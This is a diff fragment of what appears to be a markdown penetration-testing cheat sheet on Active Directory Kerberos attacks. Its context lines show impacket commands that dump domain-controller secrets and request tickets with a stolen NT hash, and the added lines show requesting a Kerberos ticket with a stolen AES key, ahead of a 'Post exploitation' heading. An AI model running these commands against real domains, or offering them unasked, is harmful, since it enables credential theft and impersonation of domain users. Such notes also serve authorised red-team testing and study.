@@ -125,6 +125,11 @@ secretsdump.py -k -no-pass dc.fqdn
 python3 getTGT.py -hashes lm:nt domain/username 
 ```
 
+-using aeskey
+
+`python3 getTGT.py -dc-ip <ip> -aesKey <aeskey> <domain>/<username>`
+
+
 - Post exploitation
 
 ```
